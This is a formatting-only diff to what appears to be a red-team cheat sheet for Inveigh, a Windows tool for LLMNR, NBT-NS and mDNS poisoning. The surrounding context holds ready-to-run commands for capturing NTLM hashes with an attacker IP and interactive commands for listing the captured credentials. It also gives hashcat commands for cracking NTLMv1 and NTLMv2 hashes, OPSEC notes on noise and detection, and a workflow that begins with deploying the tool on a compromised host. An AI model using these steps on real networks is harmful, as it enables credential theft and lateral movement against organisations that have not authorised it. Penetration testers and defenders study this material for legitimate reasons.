@@ -28,6 +28,7 @@ Invoke-Inveigh -NBNS Y -ConsoleOutput Y -FileOutput Y
 ## PowerShell Module
 
 ### Basic capture
+
 ```powershell
 Import-Module .\Inveigh.ps1
 
@@ -39,10 +40,11 @@ Invoke-Inveigh -IP <attacker_ip> -LLMNR Y -NBNS Y -mDNS Y -ConsoleOutput Y -File
 ```
 
 ### Interactive commands (while running)
+
 Press ESC to enter interactive mode:
 
 | Command | Description |
-|---------|-------------|
+| --------- | ------------- |
 | GET NTLMV1USERNAMES | List captured NTLMv1 users |
 | GET NTLMV2USERNAMES | List captured NTLMv2 users |
 | GET NTLMV1UNIQUE | Unique NTLMv1 hashes |
@@ -52,6 +54,7 @@ Press ESC to enter interactive mode:
 | STOP | Stop Inveigh |
 
 ### Stop and retrieve
+
 ```powershell
 Stop-Inveigh
 
@@ -74,6 +77,7 @@ More modern, standalone executable. Preferred for operations.
 ```
 
 ### Key flags
+
 - `-FileOutput Y` — write hashes to disk
 - `-NBNS Y` — enable NBT-NS poisoning
 - `-mDNS Y` — enable mDNS poisoning
@@ -94,6 +98,7 @@ hashcat -m 5500 inveigh_ntlmv1.txt /path/to/wordlist.txt
 ```
 
 ## OPSEC considerations
+
 - Noise level: MODERATE — responds to broadcast traffic only when requests occur
 - Raw sockets require local admin privileges
 - SMB server conflicts with Windows SMB service (port 445)
@@ -102,8 +107,9 @@ hashcat -m 5500 inveigh_ntlmv1.txt /path/to/wordlist.txt
 - Detection: unusual NBT-NS/LLMNR/mDNS responses from non-standard hosts
 
 ## Comparison with Responder
+
 | Feature | Inveigh | Responder |
-|---------|---------|-----------|
+| --------- | --------- | ----------- |
 | Platform | Windows | Linux |
 | Language | C#/.NET/PowerShell | Python |
 | LLMNR | Yes | Yes |
@@ -115,6 +121,7 @@ hashcat -m 5500 inveigh_ntlmv1.txt /path/to/wordlist.txt
 | In-memory | Yes (PS version) | No |
 
 ## Integration with AD workflow
+
 1. Deploy Inveigh on compromised Windows host
 2. Wait for NTLM hash captures (LLMNR/NBT-NS/mDNS)
 3. Crack NTLMv2 hashes offline (hashcat -m 5600)
